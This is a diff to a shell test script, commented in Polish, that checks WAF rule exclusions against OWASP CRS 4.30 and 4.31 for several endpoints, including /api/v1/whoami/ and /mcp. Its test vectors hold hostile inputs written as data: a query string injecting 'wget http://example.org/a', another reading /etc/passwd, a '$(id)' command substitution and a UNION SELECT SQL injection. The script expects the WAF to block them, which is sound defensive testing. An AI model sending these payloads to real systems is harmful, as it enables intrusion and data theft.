@@ -924,6 +924,16 @@ done
 #   10017 — DjangoQL w argumencie narzedzia na /mcp/auth -> 942100.
 # Uzasadnienia w komentarzach przy regulach.
 #
+# CRS 4.31 (obraz z 2026-11-28) usunal REQUEST_FILENAME z 932260, czyli sam
+# naprawil falszywy alarm, na ktorym stala dawna kontrola "GET
+# /api/v1/whoami/x/" — gola sciezka nie ma juz czym sie zapalic. Kontrole 10015
+# strzelaja dlatego realnym RCE w query stringu (RCE_932260), na obu sciezkach.
+# Zmierzone na CRS 4.30.0 i 4.31.0: zapala sie WYLACZNIE 932260 (plus progowe
+# 949110), `found within ARGS:x` — wiec przepuszczenie ktorejkolwiek znaczy, ze
+# 10015 zdejmuje cala regule, a nie jedna zmienna. Dokladnej sciezki (`@streq`),
+# ktorej na 4.31 nie da sie zmierzyc zadaniem, pilnuje test_waf_whoami_zakres
+# w tests/test_makefile.sh. Przypadek FP na 4.31 przechodzi tez bez 10015.
+#
 # Pola: oczekiwany wynik | opis | metoda | sciezka z query stringiem (juz
 # zakodowanym) | typ ciala (-, F = formularz, J = JSON) | cialo.
 # Grupy jak wyzej: FP z produkcji, CENA, KONTROLE (inna rodzina na tym samym
@@ -934,6 +944,7 @@ printf "%s\n" "-----------------------------------------------------------------
 NEXT_PROD='next=%2Fmultiseek%2Fresults%2F%3Fall%3D1%26print%3D1'
 NEXT_RCE='next=%2Fx%3B%24%28id%29'
 NEXT_SQLI='next=%27%20UNION%20ALL%20SELECT%20NULL%2CNULL--%20a'
+RCE_932260='x=wget%20http://example.org/a'
 MCP_META='"_meta":{"claudecode/toolUseId":"toolu_01AbCdEfGhIjKlMnOpQrStUv"}'
 MCP_DJANGOQL="{\"jsonrpc\":\"2.0\",\"id\":7,\"method\":\"tools/call\",\"params\":{$MCP_META,\"name\":\"zapytanie_autorzy\",\"arguments\":{\"q\":\"nazwisko in (\\\"Przykładowska\\\", \\\"Kowalski\\\", \\\"Nowak\\\", \\\"Wiśniewska\\\")\"}}}"
 MCP_SZUKAJ="{\"jsonrpc\":\"2.0\",\"id\":8,\"method\":\"tools/call\",\"params\":{$MCP_META,\"name\":\"szukaj_publikacji\",\"arguments\":{\"q\":\"choroby odzwierzęce\"}}}"
@@ -947,7 +958,8 @@ for para in "PASS|FP 932370 prod: next z wydruku multiseek|GET|accounts/login/?$
             "BLOK|kontrola: next z prod na innej sciezce|GET|bpp/szukaj/?$NEXT_PROD|-|" \
             "PASS|FP 932260 prod: GET /api/v1/whoami/|GET|api/v1/whoami/|-|" \
             "BLOK|kontrola: RCE w query stringu whoami|GET|api/v1/whoami/?x=%3Bcat%20%2Fetc%2Fpasswd|-|" \
-            "BLOK|kontrola: whoami na innej sciezce|GET|api/v1/whoami/x/|-|" \
+            "BLOK|kontrola: samo 932260 w argumencie whoami|GET|api/v1/whoami/?$RCE_932260|-|" \
+            "BLOK|kontrola: samo 932260 na whoami/x/|GET|api/v1/whoami/x/?$RCE_932260|-|" \
             "PASS|FP 942100+930120 prod: DjangoQL na /mcp/auth|POST|mcp/auth|J|$MCP_DJANGOQL" \
             "PASS|FP 930120: _meta Claude Code na /mcp|POST|mcp|J|$MCP_SZUKAJ" \
             "PASS|CENA: realne SQLi na /mcp/auth|POST|mcp/auth|J|$MCP_SQLI" \
